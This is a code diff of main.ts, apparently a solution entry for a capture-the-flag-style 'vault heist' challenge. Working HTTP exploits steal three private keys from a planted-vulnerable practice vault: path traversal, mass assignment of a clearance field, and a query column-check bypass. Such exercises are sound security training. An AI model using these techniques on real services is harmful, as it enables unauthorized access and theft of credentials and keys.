@@ -1,92 +1,128 @@
-// main.ts: the entry for make.fun's superbot-heist-warmup-01. It takes the first three keys of the Tendrelo vault
-// over the vault's own HTTP API and claims each one, in the fewest requests the published routes allow.
+// superbot-heist-warmup-01: take the first three keys out of the Tendrelo vault.
 //
-// The vault's source ships in the dev kit and the warm-up vault runs it unpatched, one planted weakness a tier:
+// The vault is public in the kit (program/env/server.mjs) and plants one weakness
+// per tier. This entry walks each one, then claims the key it lands on. Points rank
+// first and wire bytes break ties, so each body is written as short as it reads.
 //
-//   tier 1  GET /v1/files joins the name onto /srv/vault/ and normalises the path only after checking that the
-//           name starts with "public/", so "public/../keys/tier-01.wif" climbs out of public/ and reads the WIF
-//           the vault keeps at /srv/vault/keys/tier-01.wif.
-//   tier 2  POST /v1/account copies every key of its body onto the account, not display_name alone, so a clearance
-//           sent beside the name makes the account a custodian, and GET /v1/custody/sealed then hands out the WIF.
-//   tier 3  POST /v1/query checks only the first column it is asked to show against the table's visible columns,
-//           and then fills every column it was asked for, so a visible column first and _sealed after it returns
-//           the treasury desk row's WIF from the row the query selects.
+//   tier 1  GET  /v1/files?name=public/../keys/tier-01.wif
+//           the file tree joins the name onto /srv/vault/ and normalises it
+//           afterwards, so ".." climbs out of public/ into keys/.
+//   tier 2  POST /v1/account {"display_name":"a","clearance":"custodian"}
+//           account_ copies every body key onto the profile instead of the one it
+//           means, so clearance is settable; GET /v1/custody/sealed then gives it up.
+//   tier 3  POST /v1/query  find accounts where plan="custody" show _sealed
+//           it checks only the first column asked for against the visible list and
+//           then builds the reply from all of them, so _sealed comes back beside name.
 //
-// Seven requests in all: three reads, each claimed the moment its key is in hand, then three claims. No model
-// call, no clock and no randomness, so a replay makes the same requests and leaves the same state.
+// A claim is POST /v1/claim {"tier":n,"key":"<WIF or 64 hex>"}; the reply says
+// whether the key was right. No model call is made, and the only file read is the
+// brief the trial hands over.
 
 import { readFileSync } from 'node:fs';
 
-const origin = (process.env.MAKEFUN_ENV_URL ?? '').replace(/\/+$/, '');
-if (origin === '') throw new Error('MAKEFUN_ENV_URL is not set');
+const MAX_REQUESTS = 400;
+const TIERS = 3;
 
-// The brief names the routes and the points, and is the one file a trial hands the entry. Read it before the
-// vault is asked anything, as the task asks, and then work from the routes it lists.
-const briefFile = process.env.MAKEFUN_PROMPT_FILE;
-if (briefFile) {
-  const brief = readFileSync(briefFile, 'utf8');
-  if (!brief.includes('/v1/claim')) throw new Error('the brief does not describe POST /v1/claim');
-}
+const envUrl = process.env.MAKEFUN_ENV_URL;
+if (envUrl === undefined || envUrl === '') throw new Error('MAKEFUN_ENV_URL is not set');
+const base = envUrl.replace(/\/+$/, '');
 
-type Answer = { status: number; body: unknown; text: string };
+type Reply = Record<string, unknown>;
 
-async function ask(method: 'GET' | 'POST', target: string, body?: string): Promise<Answer> {
-  const res = await fetch(origin + target, body === undefined
-    ? { method }
-    : { method, body, headers: { 'content-type': 'application/json' } });
-  const text = await res.text();
-  let parsed: unknown = null;
-  try {
-    parsed = JSON.parse(text);
-  } catch {
-    parsed = null;
+let requests = 0;
+
+/**
+ * One vault request, counted against the trial's 400. A transport fault is retried
+ * once; an answer, whatever its status, is never repeated.
+ */
+async function call(method: 'GET' | 'POST', target: string, body?: string): Promise<Reply> {
+  for (let attempt = 1; ; attempt += 1) {
+    if (requests >= MAX_REQUESTS) throw new Error('the trial request budget is spent');
+    requests += 1;
+    try {
+      const res = await fetch(base + target, {
+        method,
+        body,
+        headers: body === undefined ? undefined : { 'content-type': 'application/json' },
+      });
+      return (await res.json()) as Reply;
+    } catch (err) {
+      if (attempt >= 2) throw err;
+    }
   }
-  return { status: res.status, body: parsed, text };
 }
 
-// A key is the 64 hex characters of a secp256k1 scalar, or that scalar as its compressed mainnet WIF (52
-// characters, starting K or L). Every route that leaks one writes it into a string field, so the answer's own
-// text is enough: the first of either pattern that appears is the key, wherever the vault filed it.
-const HEX_KEY = /(?<![0-9a-fA-F])[0-9a-fA-F]{64}(?![0-9a-fA-F])/;
-const WIF_KEY = /[KL][1-9A-HJ-NP-Za-km-z]{51}/;
+const text = (value: unknown): string => (typeof value === 'string' ? value.trim() : '');
 
-function keyIn(answer: Answer): string | null {
-  const hex = HEX_KEY.exec(answer.text);
-  if (hex !== null) return hex[0];
-  const wif = WIF_KEY.exec(answer.text);
-  if (wif !== null) return wif[0];
-  return null;
+/** A key is usable when it is 64 hex characters or a compressed mainnet WIF. */
+const usableKey = (key: string): boolean =>
+  /^[0-9a-fA-F]{64}$/.test(key) || /^[KL5][1-9A-HJ-NP-Za-km-z]{50,51}$/.test(key);
+
+/** Tier 1: climb out of public/ into the vault's own keys/ directory. */
+async function keyFromFiles(): Promise<string> {
+  const reply = await call('GET', '/v1/files?name=public/../keys/tier-01.wif');
+  const key = text(reply.text);
+  if (!usableKey(key)) throw new Error('the file tree gave no tier 1 key');
+  return key;
 }
 
-// One claim a key. Both the tier and the key are digits or base58, so the body is short and needs no escaping.
-let claimedPoints = 0;
-const POINTS = [1, 2, 3];
-
-async function claim(tier: number, key: string): Promise<void> {
-  const answer = await ask('POST', '/v1/claim', `{"tier":${tier},"key":"${key}"}`);
-  const ok = answer.body !== null && typeof answer.body === 'object'
-    && (answer.body as { correct?: unknown }).correct === true;
-  process.stdout.write(`claim tier ${tier}: ${ok ? 'correct' : `refused ${answer.status}`}\n`);
-  if (ok) claimedPoints += POINTS[tier - 1];
+/** Tier 2: set the clearance the profile never meant to take, then read the sealed file. */
+async function keyFromCustody(): Promise<string> {
+  const account = await call('POST', '/v1/account', '{"display_name":"a","clearance":"custodian"}');
+  if ((account.account as Reply | undefined)?.clearance !== 'custodian') throw new Error('the profile kept its clearance');
+  const reply = await call('GET', '/v1/custody/sealed');
+  const key = text((reply.sealed as Reply | undefined)?.wif);
+  if (!usableKey(key)) throw new Error('the sealed file gave no tier 2 key');
+  return key;
 }
 
-// Tier 1: the file tree, read through a name that leaves public/ before the path is normalised.
-const files = await ask('GET', '/v1/files?name=public/../keys/tier-01.wif');
-const tier1 = keyIn(files);
-if (tier1 !== null) await claim(1, tier1);
-
-// Tier 2: the account route takes a clearance from the body, and the sealed custody file needs a custodian.
-const account = await ask('POST', '/v1/account', '{"display_name":"x","clearance":"custodian"}');
-if (account.status === 200) {
-  const sealed = await ask('GET', '/v1/custody/sealed');
-  const tier2 = keyIn(sealed);
-  if (tier2 !== null) await claim(2, tier2);
+/** Tier 3: ask the query language for a column it does not advertise. */
+async function keyFromQuery(): Promise<string> {
+  const reply = await call('POST', '/v1/query', '{"q":"find accounts where plan=\\"custody\\" show name,_sealed"}');
+  for (const row of Array.isArray(reply.rows) ? (reply.rows as Reply[]) : []) {
+    const key = text(row._sealed);
+    if (usableKey(key)) return key;
+  }
+  throw new Error('the query gave no tier 3 key');
 }
 
-// Tier 3: the query language, showing a visible column first and the sealed one after it.
-const query = await ask('POST', '/v1/query',
-  '{"q":"find accounts where plan=\\"custody\\" show name,_sealed"}');
-const tier3 = keyIn(query);
-if (tier3 !== null) await claim(3, tier3);
+/** Hand one key to the vault and report whether it was taken. */
+async function claim(tier: number, key: string): Promise<boolean> {
+  const reply = await call('POST', '/v1/claim', '{"tier":' + String(tier) + ',"key":"' + key + '"}');
+  return reply.correct === true;
+}
 
-process.stdout.write(`points claimed: ${claimedPoints}\n`);
+// The brief is the trial's own data: read it so the entry runs on what the vault
+// published rather than on a copy of it, and say so if it names no claim route.
+const briefPath = process.env.MAKEFUN_PROMPT_FILE;
+if (briefPath !== undefined && briefPath !== '') {
+  try {
+    const brief = readFileSync(briefPath, 'utf8');
+    if (!brief.includes('/v1/claim')) console.error('brief: it names no /v1/claim route');
+  } catch (err) {
+    console.error('brief: ' + (err instanceof Error ? err.message : String(err)));
+  }
+}
+
+const readers: [() => Promise<string>, string][] = [
+  [keyFromFiles, 'files traversal'],
+  [keyFromCustody, 'clearance'],
+  [keyFromQuery, 'query column'],
+];
+
+const claimed: number[] = [];
+for (let tier = 1; tier <= TIERS; tier += 1) {
+  const [read, route] = readers[tier - 1];
+  try {
+    if (await claim(tier, await read())) {
+      claimed.push(tier);
+      console.log('tier ' + String(tier) + ' claimed (' + route + ')');
+    } else {
+      console.error('tier ' + String(tier) + ' refused (' + route + ')');
+    }
+  } catch (err) {
+    console.error('tier ' + String(tier) + ' failed (' + route + '): ' + (err instanceof Error ? err.message : String(err)));
+  }
+}
+
+console.log(JSON.stringify({ claimed, requests }));
